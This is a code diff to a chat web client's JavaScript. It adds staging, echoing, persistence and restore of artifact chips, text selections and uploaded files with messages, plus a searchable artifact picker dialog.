@@ -10122,6 +12642,10 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
   // never persisted can take it back out of the transcript when the text
   // returns to the composer (TEAG-126); delivered submits never read it.
   const echoedBubble = echo ? [...$("chat-messages").querySelectorAll(".msg.msg-user")].pop() || null : givenEl;
+  // The chips the composer showed ride on the echo too (the persisted row
+  // carries them server-composed; the echo is drawn before that exists).
+  if (echo && echoedBubble) _decorateArtifactChips(echoedBubble, pendingArtifacts);
+  if (echo && echoedBubble && pendingSelection) _decorateSelectionQuote(echoedBubble, pendingSelection);
   // A submit that never leaves this tab AFTER its bubble is on screen and
   // the composer emptied — the readiness wait timing out, the socket gone
   // before the send, the send itself throwing — is tracked under its own id
@@ -10132,8 +12656,11 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
   // is still the one on screen, kept for that conversation's next open
   // (its reconciliation) when the reader has moved on.
   const _neverLeft = () => {
+    _dropDraft();
     _pendingUndeliveredSubmits.set(submitId, { chatId: submitChatId, text, el: echoedBubble, afterMessageId });
     _persistPendingSubmits(submitChatId);
+    _attachSubmitArtifacts(submitId, pendingArtifacts);
+    _attachSubmitSelection(submitId, pendingSelection);
     _restoreUndeliveredSubmits(submitChatId, { only: submitId, note: false });
   };
   lastUserText = text;
@@ -10163,7 +12690,10 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
     // send that then fails marks THIS bubble not sent instead of drawing
     // the text a second time, and two cards open at once each keep their
     // own (review on #2701, rounds 12-13).
-    if (await onboardingOnUserMessage(rawText, { composedText: text, bubble: echoedBubble })) {
+    const onboardingTook = await onboardingOnUserMessage(rawText, { composedText: text, bubble: echoedBubble, artifacts: pendingArtifacts, selection: pendingSelection });
+    if (onboardingTook) {
+      _dropDraft();
+      if (onboardingTook !== "resubmit") _restoreSelection();
       setTurnInFlight(false);
       return;
     }
@@ -10221,7 +12751,12 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
     return;
   }
   try {
-    ws.send(JSON.stringify({ type: "user_msg", text, client_msg_id: submitId }));
+    // `artifacts` (refs only) rides beside the text when chips were staged:
+    // the server resolves each as the sender and refuses the whole message
+    // (an `error` frame naming this submit) when one is not readable — see
+    // `_takeBackRefusedArtifacts`.
+    ws.send(JSON.stringify({ type: "user_msg", text, client_msg_id: submitId, ..._artifactsField(picker, pendingArtifacts), ...(pendingSelection ? { selection: pendingSelection.wire } : {}) }));
+    _dropDraft();
   } catch (_) {
     // Closed between the readiness check and the send: nothing left.
     setStatus("WebSocket dropped before the message could be sent.", "error");
@@ -10235,11 +12770,230 @@ async function submitUserMessage(text, { echo = true, submitId: givenId = null, 
   // Compared against the RAW composer text: an attachment reference the
   // composer appended is not the reader editing the suggestion.
   _recordNextActionAccept(nextActionSeed, rawText);
+  _journeyTag("chat_first_token", ws);
   // From here until we hear back, this submit's fate is unknown to the
   // client — there is no delivery ack on this wire. See
   // `_pendingUndeliveredSubmits`' own comment (TEAG-126).
   _pendingUndeliveredSubmits.set(submitId, { chatId: submitChatId, text, el: echoedBubble, afterMessageId });
   _persistPendingSubmits(submitChatId);
+  _attachSubmitArtifacts(submitId, pendingArtifacts);
+  _attachSubmitAttachments(submitId, pendingAttachments);
+  _attachSubmitSelection(submitId, pendingSelection);
+}
+
+/** Artifacts a resend hands back to `submitUserMessage`, keyed by the
+ *  submit id it keeps (`_resendUnsentSubmit`); read and dropped at the top
+ *  of the submit. A handoff rather than an option so the signature every
+ *  pinned caller uses stays what it is. */
+const _resendArtifacts = new Map();
+
+/** The files a resend hands back the same way: a not-sent row owns the
+ *  files it was sent with, and its Resend is what sends them again — so a
+ *  refusal of the resent message still finds them on the new entry. */
+const _resendAttachments = new Map();
+
+const _resendSelections = new Map();
+
+function _attachSubmitSelection(submitId, selection) {
+  const p = _pendingUndeliveredSubmits.get(submitId);
+  if (!p || !selection || !selection.wire) return;
+  p.selection = selection;
+  _persistPendingSubmits(p.chatId);
+}
+
+function _decorateSelectionQuote(el, selection) {
+  if (!el || !selection || !selection.staged || el.querySelector(".msg-selection-quote")) return;
+  const body = el.querySelector(".msg-body") || el;
+  const quote = document.createElement("span");
+  quote.className = "msg-selection-quote";
+  const d = window.ArtifactSelectionPanel ? window.ArtifactSelectionPanel.describe(selection.staged) : null;
+  quote.textContent = (d && d.text) || "";
+  if (quote.textContent) body.insertBefore(quote, body.firstChild);
+}
+
+/** The send is refused client-side while the picker holds more chips than
+ *  the cap — only a restore that must not drop anything puts it there.
+ *  True when refused (the strip's own sentence is toasted); the server's
+ *  cap stays the backstop. */
+function _refuseOverCapArtifacts(picker) {
+  if (!picker || typeof picker.overCap !== "function" || !picker.overCap()) return false;
+  showToast(picker.overCapLabel(), "warn");
+  return true;
+}
+
+/** Record the chips a tracked submit carried, so a take-back can re-stage
+ *  them and a resend can send them again. */
+function _attachSubmitArtifacts(submitId, artifacts) {
+  const p = _pendingUndeliveredSubmits.get(submitId);
+  if (!p || !Array.isArray(artifacts) || !artifacts.length) return;
+  p.artifacts = artifacts;
+  // Saved with the tracker: a Resend after a refresh sends them again
+  // (review P2 — an artifact-only message used to vanish).
+  _persistPendingSubmits(p.chatId);
+}
+
+/** Record the files a tracked submit carried (the ones that did not fail
+ *  to upload), so a refused message's Restore can hand them back to the
+ *  attachment strip as chips and a refresh keeps the ready ones
+ *  (`_persistPendingSubmits`). */
+function _attachSubmitAttachments(submitId, attachments) {
+  const p = _pendingUndeliveredSubmits.get(submitId);
+  const files = (Array.isArray(attachments) ? attachments : []).filter((a) => a && a.status !== "failed");
+  if (!p || !files.length) return;
+  p.attachments = files;
+  _persistPendingSubmits(p.chatId);
+}
+
+/** A resubmit that carries artifacts (the onboarding gap resolver's card,
+ *  which re-sends the message it interrupted): a fresh submit id with the
+ *  chips parked for `submitUserMessage` to pick up. */
+function _submitIdCarrying(artifacts, selection) {
+  const id = _newSubmitId();
+  if (Array.isArray(artifacts) && artifacts.length) _resendArtifacts.set(id, artifacts);
+  if (selection && selection.wire) _resendSelections.set(id, selection);
+  return id;
+}
+
+/** The persisted row's raw text behind a split (chips + question) row, as a
+ *  closed disclosure — the parse has no server marker, so what a row hides
+ *  behind its chips is always one click away (review: a forged block from
+ *  another sender must not be able to hide text from the owner). */
+function _originalTextDisclosure(content) {
+  const details = document.createElement("details");
+  details.className = "msg-artifact-original";
+  const summary = document.createElement("summary");
+  summary.textContent = "Show original text";
+  details.appendChild(summary);
+  const pre = document.createElement("pre");
+  pre.className = "msg-artifact-original__text";
+  pre.textContent = String(content || "");
+  details.appendChild(pre);
+  return details;
+}
+
+/** `{ artifacts: [{ref}] }` for the frame when chips were staged, `{}` otherwise. */
+function _artifactsField(picker, artifacts) {
+  return picker && Array.isArray(artifacts) && artifacts.length ? { artifacts: picker.toWire(artifacts) } : {};
+}
+
+/** The text-only chip row for attached artifacts (title · vN) — the same
+ *  node a persisted row's block renders as, prepended to a bubble drawn
+ *  from the bare text (the optimistic echo, an unsent re-draw). */
+function _artifactChipsNode(items) {
+  const chips = document.createElement("div");
+  chips.className = "msg-artifact-chips";
+  for (const item of items) {
+    const chip = document.createElement("span");
+    chip.className = "msg-artifact-chip";
+    chip.appendChild(iconEl("file-text", "msg-artifact-chip-icon"));
+    const label = document.createElement("span");
+    label.textContent = window.ChatArtifactPicker.chipLabel(item);
+    chip.appendChild(label);
+    chips.appendChild(chip);
+  }
+  return chips;
+}
+
+function _uploadChipsNode(files) {
+  const chips = document.createElement("div");
+  chips.className = "msg-artifact-chips msg-upload-chips";
+  for (const file of files) {
+    const chip = document.createElement("span");
+    chip.className = "msg-artifact-chip msg-upload-chip";
+    chip.appendChild(iconEl("file-text", "msg-artifact-chip-icon"));
+    const label = document.createElement("span");
+    label.textContent = file.name;
+    chip.appendChild(label);
+    chips.appendChild(chip);
+  }
+  return chips;
+}
+
+function _decorateArtifactChips(el, items) {
+  if (!el || !window.ChatArtifactPicker || !Array.isArray(items) || !items.length) return;
+  if (el.querySelector(".msg-artifact-chips:not(.msg-upload-chips)")) return;
+  const body = el.querySelector(".msg-body") || el;
+  body.insertBefore(_artifactChipsNode(items), body.firstChild);
+}
+
+/** A submit the server refused for its artifacts (`artifact_not_found`,
+ *  `artifacts_invalid` — an `error` frame naming the submit, `persisted:
+ *  false`): the message never became a row. The entry STAYS in the tracker,
+ *  flagged, drawn as "Not sent" with Restore and Discard — whatever the
+ *  composer holds. Nothing moves into the composer on its own: text put back
+ *  there merged with a draft typed since, chips put back there evicted the
+ *  reader's newer picks under the cap, and a one-time note offering them
+ *  back was retired by the next user bubble — three ways the message was lost.
+ *  The row owns the message — its text, its artifact chips and its uploaded
+ *  files — durable across a reload, spared by the nack that follows the
+ *  error frame (`_settlePendingSubmit`), and the reader's to settle: Restore
+ *  (`_restoreRefusedSubmit`) is the only way its content enters the
+ *  composer. The note the generic error path renders right after says why
+ *  it was refused. */
+function _takeBackRefusedArtifacts(chatId, clientMsgId) {
+  if (!clientMsgId || chatId !== currentChatId) return false;
+  const p = _pendingUndeliveredSubmits.get(clientMsgId);
+  if (!p) return false;
+  p.refused = true;
+  _markUnsent(clientMsgId, p);
+  return true;
+}
+
+/** Restore on a refused submit's "Not sent" row (and what a Resend on one
+ *  does instead of sending — the same unreadable reference would only be
+ *  refused again): out of the tracker, its bubble down, its text into the
+ *  composer — never over a draft typed since: appended after it, on its own
+ *  paragraph — its chips staged, and its uploaded files back in the
+ *  attachment strip as chips with their lines taken out of the text
+ *  (`ChatAttachments.stripLines`, the inverse of `composeText`). ALL OR
+ *  NOTHING: when the row's chips or files would not fit beside what is
+ *  staged, nothing moves (no chip is dropped from either side), the row
+ *  stays and says what to do. True when restored. */
+function _restoreRefusedSubmit(id) {
+  const p = _pendingUndeliveredSubmits.get(id);
+  if (!p || !p.refused || p.chatId !== currentChatId) return false;
+  const picker = window.ChatArtifactPicker || null;
+  const arts = Array.isArray(p.artifacts) ? p.artifacts : [];
+  const files = (Array.isArray(p.attachments) ? p.attachments : []).filter((f) => f && f.status === "ready" && f.path);
+  if (picker && arts.length && !picker.canStage(arts)) {
+    _noteOnUnsentRow(p.el, "Remove some attached artifacts first.");
+    return false;
+  }
+  if (files.length && !ChatAttachments.canAdd(files.length)) {
+    _noteOnUnsentRow(p.el, "Remove some attached files first.");
+    return false;
+  }
+  if (p.selection && !_canRestoreDockSelection(p.selection)) {
+    _noteOnUnsentRow(p.el, "Show the same artifact version beside the chat, or clear the current selection, then Restore.");
+    return false;
+  }
+  _pendingUndeliveredSubmits.delete(id);
+  _persistPendingSubmits(p.chatId);
+  if (p.el && p.el.isConnected) p.el.remove();
+  const ta = $("chat-input");
+  const text = files.length ? ChatAttachments.stripLines(p.text, files) : p.text;
+  if (ta && text) {
+    ta.value = ta.value.trim() ? ta.value.replace(/\s+$/, "") + "\n\n" + text : text;
+    autosizeComposer();
+  }
+  for (const f of files) ChatAttachments.addUploaded({ uploadName: f.uploadName, path: f.path, kind: f.kind, uploadChatId: p.chatId, uploadId: f.uploadId || null });
+  if (picker && arts.length) picker.restore(arts);
+  if (p.selection) _restoreDockSelection(p.selection);
+  return true;
+}
+
+/** One short sentence on a "Not sent" row (replacing the last one), for a
+ *  Restore that could not go through. */
+function _noteOnUnsentRow(el, text) {
+  const row = el && el.isConnected ? el.querySelector(".msg-unsent") : null;
+  if (!row) return;
+  let note = row.querySelector(".msg-unsent__note");
+  if (!note) {
+    note = document.createElement("span");
+    note.className = "msg-unsent__note";
+    row.appendChild(note);
+  }
+  note.textContent = text;
 }
 
 /** Publish the composer's REAL height as `--chat-composer-h` on the shell.
@@ -10285,6 +13039,10 @@ function _syncComposerHeightVar() {
 function autosizeComposer() {
   const ta = $("chat-input");
   if (!ta) return;
+  // Every write to the composer — typing, a chip, history, a refill — ends
+  // here, which makes this the one place the tab's draft stays in step with
+  // what is on screen (TEAG-205).
+  _saveComposerDraft(ta.value);
   ta.style.height = "auto";
   // Empty composer → keep the CSS height (rows / min-height). In the
   // centered empty-state column a textarea's scrollHeight comes back as
@@ -10308,6 +13066,26 @@ if (typeof ResizeObserver === "function") {
   if (_composerForm) new ResizeObserver(_syncComposerHeightVar).observe(_composerForm);
 }
 
+const _THREAD_TOP_ROW_SELECTOR =
+  ".cloud-chat-main > .cloud-chat-subject, .cloud-chat-main > .cloud-chat-artifacts, .cloud-chat-main > .cloud-chat-artifact-questions";
+
+function _syncThreadTopHeightVar() {
+  const shell = document.querySelector(".cloud-chat-shell");
+  if (!shell) return;
+  let total = 0;
+  document.querySelectorAll(_THREAD_TOP_ROW_SELECTOR).forEach((row) => {
+    if (!row.hidden) total += Math.ceil(row.offsetHeight);
+  });
+  const next = `${total}px`;
+  if (shell.style.getPropertyValue("--chat-thread-top-h") === next) return;
+  shell.style.setProperty("--chat-thread-top-h", next);
+}
+
+if (typeof ResizeObserver === "function") {
+  const _threadTopObserver = new ResizeObserver(_syncThreadTopHeightVar);
+  document.querySelectorAll(_THREAD_TOP_ROW_SELECTOR).forEach((row) => _threadTopObserver.observe(row));
+}
+
 // #new-chat is the sidebar's +New chat button (topnav) OR the rail's
 // "New chat" nav item, which is an <a href="/chat">. On /chat we start a
 // fresh conversation IN PLACE, so preventDefault() stops the anchor from
@@ -10325,9 +13103,12 @@ async function startNewChatFromGesture() {
   // sidebar + history round trips and then popped it back up — or a thread,
   // where the hero is already hidden and the call did nothing. `newChat`
   // draws the new session's landing the moment the create returns.
+  const journey = _journeyStart("chat_new");
+  _pendingMemoryOff = false;
   try {
     await newChat();
   } catch (err) {
+    _journeyDrop("chat_new", journey);
     // Session creation failed (backend down / chat disabled): restore the
     // pre-conversation state instead of leaving a blank panel, and say why.
     // Fully reset the session pointers too — otherwise the next submit
@@ -10336,6 +13117,7 @@ async function startNewChatFromGesture() {
     if (ws) { ws.close(); ws = null; }
     currentChatId = null;
     _syncSubjectLine(null);
+    _syncArtifactsStrip(null);
     ChatAttachments.setChatId(currentChatId);
     window.agnesSessionStatus?.setCurrent(null);
     // "New chat" is an explicit ask for the default agent, so a pick from the
@@ -10360,6 +13142,8 @@ $("new-chat")?.addEventListener("click", (e) => {
 
 $("chat-form").onsubmit = async (e) => {
   e.preventDefault();
+  // The text on screen is already on its way — see `_holdComposer`.
+  if (_composerHeld) return;
   const text = $("chat-input").value.trim();
   await submitUserMessage(text);
 };
@@ -10403,7 +13187,7 @@ $("chat-input").addEventListener("keydown", (e) => {
   // same as a shell only recalling once you're on the top line); once
   // browsing is underway either key keeps cycling regardless of caret
   // position so Up/Down chain smoothly like a real history stack.
-  if (e.key === "ArrowUp" || e.key === "ArrowDown") {
+  if ((e.key === "ArrowUp" || e.key === "ArrowDown") && !_composerHeld) {
     const ta = e.target;
     const atStart = ta.selectionStart === 0 && ta.selectionEnd === 0;
     if (e.key === "ArrowUp" && (_historyBrowsing || atStart) && _historyPos > 0) {
@@ -10442,6 +13226,7 @@ $("chat-input").addEventListener("keydown", (e) => {
   }
 });
 $("chat-input").addEventListener("input", () => {
+  _composerInputGen += 1;
   // A composer emptied by hand no longer holds a suggestion: whatever the
   // reader types next is theirs, not an edit of a chip (spec 2026-09-16 §1.1).
   if (_composerSeed && !$("chat-input").value.trim()) _composerSeed = null;
@@ -10452,6 +13237,8 @@ $("chat-input").addEventListener("input", () => {
   _historyBrowsing = false;
   autosizeComposer();
   _onSlashInputChanged();
+  // An edited fold request is the reader's own text now; drop its note.
+  _syncFoldCommentNote();
 });
 
 // ---------- Slash menu (skills/commands) ----------------------------------
@@ -11071,13 +13858,58 @@ const ChatAttachments = (() => {
    *  and a hidden instruction bolted onto their message is exactly the thing
    *  that makes an answer look like it came from nowhere.
    */
+  /** The one line that names an attached file to the agent. */
+  function _lineFor(f) {
+    return f.kind === "image"
+      ? `[Attached image: ${f.path} — open it with the Read tool before answering.]`
+      : `[Attached file: ${f.path} — read it from your working directory before answering.]`;
+  }
+
+  const _UPLOAD_LINE =
+    /^\[Attached (image|file): (uploads\/[^\]\n]+?) — (?:open it with the Read tool|read it from your working directory) before answering\.\]$/;
+
+  function splitUploadLines(text) {
+    const files = [];
+    const kept = [];
+    let afterLine = false;
+    for (const line of String(text || "").split("\n")) {
+      const hit = _UPLOAD_LINE.exec(line.trim());
+      if (hit) {
+        files.push({ kind: hit[1], path: hit[2], name: hit[2].slice(hit[2].lastIndexOf("/") + 1) });
+        while (kept.length && !kept[kept.length - 1].trim()) kept.pop();
+        afterLine = true;
+      } else if (afterLine && !line.trim()) {
+        continue;
+      } else {
+        afterLine = false;
+        kept.push(line);
+      }
+    }
+    return { files, rest: kept.join("\n").trim() };
+  }
+
+  function _announceUpload() {
+    document.dispatchEvent(new CustomEvent("agnes:upload-complete"));
+  }
+
   function composeText(text, files) {
-    const lines = files.map((f) =>
-      f.kind === "image"
-        ? `[Attached image: ${f.path} — open it with the Read tool before answering.]`
-        : `[Attached file: ${f.path} — read it from your working directory before answering.]`
-    );
-    return [String(text || "").trim(), lines.join("\n")].filter(Boolean).join("\n\n");
+    const given = String(text || "");
+    // A Resend of a not-sent row whose text is already the composed one
+    // hands its files in again: a line the text carries is not added twice.
+    const lines = files.map(_lineFor).filter((line) => !given.includes(line));
+    return [given.trim(), lines.join("\n")].filter(Boolean).join("\n\n");
+  }
+
+  /** The inverse of `composeText`: the text without the lines naming
+   *  `files`, blank runs collapsed — what Restore puts back into the
+   *  composer when a refused message's files go back to the strip as chips
+   *  (#3028). Pure. */
+  function stripLines(text, files) {
+    const drop = new Set((files || []).filter((f) => f && f.path).map(_lineFor));
+    const kept = String(text || "")
+      .split("\n")
+      .filter((line) => !drop.has(line.trim()));
+    return kept.join("\n").replace(/\n{3,}/g, "\n\n").trim();
   }
 
   /** Every FILE on a clipboard/drag payload.
@@ -11206,12 +14038,15 @@ const ChatAttachments = (() => {
       if (res.ok) {
         const data = await res.json();
         item.status = "ready";
+        item.uploadChatId = chatId;
         item.path = data.workspace_path || `uploads/${item.uploadName}`;
+        item.uploadId = data.upload_id || null;
         // Set only when the server decided this file cannot reach an
         // already-running engine-backed sandbox mid-conversation (TEAG-95) —
         // surfaced next to the chip so the user learns it before sending,
         // not only from the agent's own note after the fact.
         item.deliveryWarning = data.delivery_warning || null;
+        _announceUpload();
       } else {
         let msg = "Upload failed.";
         if (res.status === 413) msg = "Too large — max 20 MB per attachment.";
@@ -11287,7 +14122,7 @@ const ChatAttachments = (() => {
    *  Returns false (with the same toast ``add()`` shows) when the strip is
    *  already full — the file is on the server either way, only the chip is
    *  refused. */
-  function addUploaded({ uploadName, path, kind, deliveryWarning = null }) {
+  function addUploaded({ uploadName, path, kind, deliveryWarning = null, uploadChatId = null, uploadId = null }) {
     if (_items.length >= MAX_ITEMS) {
       showToast(`Up to ${MAX_ITEMS} attachments per message.`, "warn");
       return false;
@@ -11297,6 +14132,8 @@ const ChatAttachments = (() => {
       id: `att-${_seq}`,
       file: null,
       uploadName,
+      uploadChatId,
+      uploadId,
       kind,
       status: "ready",
       path,
@@ -11307,6 +14144,7 @@ const ChatAttachments = (() => {
       promise: null,
     });
     _render();
+    _announceUpload();
     return true;
   }
 
@@ -11317,8 +14155,18 @@ const ChatAttachments = (() => {
     _render();
   }
 
+  function readyUploads() {
+    return _items.filter((i) => i.status === "ready" && i.uploadId && i.uploadChatId);
+  }
+
   function count() {
     return _items.length;
+  }
+
+  /** Whether `n` more chips fit under the cap — asked before a Restore
+   *  re-adds a refused message's files, so it is all or nothing. */
+  function canAdd(n) {
+    return _items.length + n <= MAX_ITEMS;
   }
 
   /** Hand the pending items to a send and clear the strip in the same tick —
@@ -11615,9 +14463,11 @@ const ChatAttachments = (() => {
     // first assignment (`_chatId` still null, e.g. an upload that creates
     // its own session) is exempt, so that upload's own chips survive it.
     if (_chatId && next !== _chatId && _items.length) {
-      _items = [];
+      const kept = next ? _items.filter((item) => item.uploadChatId === next) : [];
+      const dropped = _items.length > kept.length;
+      _items = kept;
       _render();
-      showToast("Attachments from the previous conversation were left behind.", "warn");
+      if (dropped) showToast("Attachments from the previous conversation were left behind.", "warn");
     }
     _chatId = next;
   }
@@ -11685,6 +14535,9 @@ const ChatAttachments = (() => {
     add,
     addUploaded,
     count,
+    readyUploads,
+    canAdd,
+    stripLines,
     take,
     restore,
     settle,
@@ -11695,11 +14548,12 @@ const ChatAttachments = (() => {
     refuseIfCoDrive,
     refuseIfFull,
     composeText,
+    splitUploadLines,
     uploadName,
     // Exposed for tests (tests/test_chat_paste_attachments_ui.py runs these
     // under node against the shipped source).
     _pure: {
-    safeUploadName, kindFor, composeText, filesFromTransfer, stampFor,
+    safeUploadName, kindFor, composeText, splitUploadLines, stripLines, filesFromTransfer, stampFor,
     dragHasFiles: _dragHasFiles, urlFromTransfer,
   },
   };
@@ -11708,6 +14562,23 @@ const ChatAttachments = (() => {
 // A paste/drop upload before any session exists gets one now (TEAG-212) —
 // see `_ensureUploadChatId` and `_resolveChatId`'s own comments.
 ChatAttachments.setChatIdResolver(_ensureUploadChatId);
+
+// Artifacts staged from "+ → Artifact" (#2983 PR D) show as chips in their
+// own strip beside the attachments; the classic script owns the list, this
+// module lends it the inline-icon factory.
+if (window.ChatArtifactPicker) {
+  window.ChatArtifactPicker.bindStrip(
+    $("chat-artifact-chips"),
+    (name) => iconEl(name),
+    (item) => _showBesideChatButton(item, "cloud-chat-artifact-dock-btn is-chip"),
+  );
+}
+// Gap C (TEAG-126) for the chips: a 401 mid-submit stashed them with the
+// draft; re-staged here, after the strip exists.
+if (_recoveredDraftArtifacts.length && window.ChatArtifactPicker) {
+  window.ChatArtifactPicker.restore(_recoveredDraftArtifacts);
+  _recoveredDraftArtifacts = [];
+}
 
 // Gap C (TEAG-126): a 401 mid-submit stashed the draft's already-uploaded
 // attachments with the text; the files still sit in the workspace, only the
@@ -11718,6 +14589,8 @@ if (_recoveredDraftAttachments.length) {
       uploadName: String(a.uploadName || a.path || "file"),
       path: String(a.path),
       kind: a.kind || "document",
+      uploadId: a.uploadId || null,
+      uploadChatId: a.uploadChatId || null,
       status: "ready",
       promise: null,
       previewUrl: null,
@@ -12086,9 +14959,14 @@ if (_recoveredDraftAttachments.length) {
 
         if (res.ok) {
           const data = await res.json();
+          const tableRequested = !!(dataRegisterCb && dataRegisterCb.checked);
           closeOverlay(DATA_OVERLAY);
           resetDataDialog();
-          showToast(data.hint || "File uploaded to your workspace.", "ok", { durationMs: 5000 });
+          if (tableRequested && !data.table_name) {
+            showToast(data.hint || "File uploaded, but it could not be registered as a table.", "warn", { durationMs: 9000 });
+          } else {
+            showToast(data.hint || "File uploaded to your workspace.", "ok", { durationMs: 5000 });
+          }
           // Same sentence the composer chip shows: on an engine-backed instance
           // a file over the per-turn ceiling cannot reach a conversation that is
           // already running. The green toast alone read as "delivered".
@@ -12103,6 +14981,8 @@ if (_recoveredDraftAttachments.length) {
             path: data.workspace_path || `uploads/${uploadName}`,
             kind: "data",
             deliveryWarning: data.delivery_warning || null,
+            uploadChatId: chatId,
+            uploadId: data.upload_id || null,
           });
         } else {
           let msg = "Upload failed.";
@@ -12430,6 +15310,8 @@ if (_recoveredDraftAttachments.length) {
             path: data.workspace_path || `uploads/${uploadName}`,
             kind,
             deliveryWarning: data.delivery_warning || null,
+            uploadChatId: chatId,
+            uploadId: data.upload_id || null,
           });
         } else {
           let msg = "Upload failed.";
@@ -12608,7 +15490,9 @@ if (_recoveredDraftAttachments.length) {
       ChatAttachments.restore([
         {
           id: `att-existing-${data.id}`,
+          uploadId: data.id,
           uploadName: data.filename,
+          uploadChatId: chatId,
           path: `uploads/${data.filename}`,
           kind: ChatAttachments._pure.kindFor(data.filename, ""),
           status: "ready",
@@ -12653,6 +15537,178 @@ if (_recoveredDraftAttachments.length) {
     }
   }
 
+  // ── Dialog 5: Attach an artifact (Ask Agnes in Artifacts, #2983 PR D) ────
+  //
+  // A searchable picker over the artifacts the reader can read — the same
+  // `GET /api/artifacts?view=all` list /artifacts shows, filtered client-side
+  // as they type (`ChatArtifactPicker.filterRows`) and re-queried server-side
+  // (`q=`) when the typed text is longer than the loaded page would cover.
+  // The box also takes a pasted artifact link: `ChatArtifactPicker.parseRef`
+  // extracts only the REFERENCE, and the server resolves it as the sender
+  // when the message goes — a link to something the reader cannot read is
+  // refused then, naming nothing. Picking stages a chip above the composer
+  // (`ChatArtifactPicker.stage`); nothing is read or charged before Send.
+  // Rows are built with createElement/textContent — titles and owner
+  // names are other people's strings reaching the DOM.
+
+  const ARTIFACT_OVERLAY = "chat-artifact-overlay";
+  wireCloseButtons(ARTIFACT_OVERLAY);
+
+  const artifactSearchEl = $("chat-artifact-search");
+  const artifactStatusEl = $("chat-artifact-status");
+  const artifactEmptyEl = $("chat-artifact-empty");
+  const artifactListEl = $("chat-artifact-list");
+  const artifactErrorEl = $("chat-artifact-error");
+  const artifactPasteBtn = $("chat-artifact-paste-submit");
+  const ARTIFACT_PAGE = 50;
+  let _artifactRows = [];
+  // The query `_artifactRows` answers ("" = the unqueried initial page).
+  let _artifactRowsQuery = "";
+  let _artifactLoadSeq = 0;
+
+  /** Stage one item and tell the reader what happened; closes the dialog on
+   *  success so the chip is the next thing they see. */
+  function _stageArtifact(item) {
+    const picker = window.ChatArtifactPicker;
+    if (!picker || !item) return;
+    const outcome = picker.stage(item);
+    if (outcome === "added") {
+      showToast(`${picker.chipLabel(item)} will go with your next message.`, "ok");
+      closeOverlay(ARTIFACT_OVERLAY);
+    } else if (outcome === "duplicate") {
+      showToast("That artifact is already attached.", "warn");
+    } else if (outcome === "full") {
+      showToast(`At most ${picker.MAX} artifacts per message — remove one first.`, "warn");
+    } else {
+      showDialogError(artifactErrorEl, "That is not an artifact id or link.");
+    }
+  }
+
+  function _renderArtifactRow(row) {
+    const picker = window.ChatArtifactPicker;
+    const li = document.createElement("li");
+    li.className = "cloud-chat-existing-upload-row cloud-chat-artifact-row";
+    const info = document.createElement("span");
+    info.className = "cloud-chat-existing-upload-info";
+    const name = document.createElement("span");
+    name.className = "cloud-chat-existing-upload-name";
+    name.textContent = (typeof row.title === "string" && row.title.trim()) || "Untitled artifact";
+    info.appendChild(name);
+    const meta = document.createElement("span");
+    meta.className = "cloud-chat-existing-upload-meta";
+    const bits = [];
+    if (row.owner_name || row.owner_email) bits.push(String(row.owner_name || row.owner_email));
+    if (Number.isInteger(row.head_version)) bits.push(`v${row.head_version}`);
+    const when = _fmtWhen(row.updated_at);
+    if (when) bits.push(when);
+    meta.textContent = bits.join(" · ");
+    info.appendChild(meta);
+    li.appendChild(info);
+    const btn = document.createElement("button");
+    btn.type = "button";
+    btn.className = "btn btn-secondary cloud-chat-existing-upload-use";
+    const already = picker && picker.list().some((i) => i.id === row.id || i.ref === row.id);
+    if (already) {
+      btn.textContent = "Attached";
+      btn.disabled = true;
+    } else {
+      btn.textContent = "Attach";
+      btn.addEventListener("click", () => _stageArtifact(picker.itemFromRow(row)));
+    }
+    li.appendChild(btn);
+    return li;
+  }
+
+  /** The reference a pasted value names, or null when the box holds search
+   *  text. A link (`http…`, or a path) is always a reference; a bare token
+   *  counts only at id length (`secrets.token_urlsafe(18)` is 24 chars), so
+   *  a short word like "revenue" — which the ref charset also admits — is
+   *  searched, not attached. */
+  function _pastedArtifactRef(query) {
+    const picker = window.ChatArtifactPicker;
+    const q = String(query || "").trim();
+    if (!picker || !q) return null;
+    const ref = picker.parseRef(q);
+    if (!ref) return null;
+    const isLink = /^https?:\/\//i.test(q) || q.startsWith("/");
+    return isLink || q.length >= 20 ? ref : null;
+  }
+
+  function _paintArtifactRows() {
+    const picker = window.ChatArtifactPicker;
+    const query = artifactSearchEl ? artifactSearchEl.value : "";
+    const pastedRef = _pastedArtifactRef(query);
+    // A pasted link (or id) is offered as its own action rather than matched
+    // against titles — it names something the list may not hold.
+    if (artifactPasteBtn) artifactPasteBtn.hidden = !pastedRef;
+    // Rows loaded for a query are the server's answer (it also matches
+    // summary, keywords and tags); only the unqueried list is narrowed here.
+    const rows = picker ? picker.rowsToShow(_artifactRows, _artifactRowsQuery, pastedRef ? "" : query) : _artifactRows;
+    artifactListEl.replaceChildren(...rows.map(_renderArtifactRow));
+    artifactEmptyEl.hidden = rows.length > 0 || !!pastedRef;
+  }
+
+  async function _loadArtifacts(q) {
+    const seq = ++_artifactLoadSeq;
+    clearDialogError(artifactErrorEl);
+    artifactStatusEl.hidden = false;
+    try {
+      const qs = new URLSearchParams({ view: "all", include_trashed: "false", sort: "updated", limit: String(ARTIFACT_PAGE) });
+      if (q) qs.set("q", q.slice(0, 200));
+      const res = await fetch(`/api/artifacts?${qs.toString()}`, { credentials: "same-origin" });
+      if (seq !== _artifactLoadSeq) return;
+      if (!res.ok) {
+        const msg = await requestErrorCopy(res, "Could not load your artifacts.");
+        showDialogError(artifactErrorEl, msg, await _responseTone(res));
+        return;
+      }
+      const body = await res.json();
+      if (seq !== _artifactLoadSeq) return;
+      _artifactRows = Array.isArray(body && body.data) ? body.data : [];
+      _artifactRowsQuery = q ? q.trim() : "";
+      _paintArtifactRows();
+    } catch (err) {
+      if (seq !== _artifactLoadSeq) return;
+      showDialogError(artifactErrorEl, "Could not load your artifacts: " + String(err));
+    } finally {
+      if (seq === _artifactLoadSeq) artifactStatusEl.hidden = true;
+    }
+  }
+
+  let _artifactSearchTimer = null;
+  function _openArtifactPicker() {
+    if (artifactSearchEl) artifactSearchEl.value = "";
+    if (artifactPasteBtn) artifactPasteBtn.hidden = true;
+    artifactListEl.replaceChildren();
+    artifactEmptyEl.hidden = true;
+    _loadArtifacts("");
+    if (artifactSearchEl) artifactSearchEl.focus();
+  }
+
+  function _stagePastedArtifact() {
+    const picker = window.ChatArtifactPicker;
+    const ref = _pastedArtifactRef(artifactSearchEl ? artifactSearchEl.value : "");
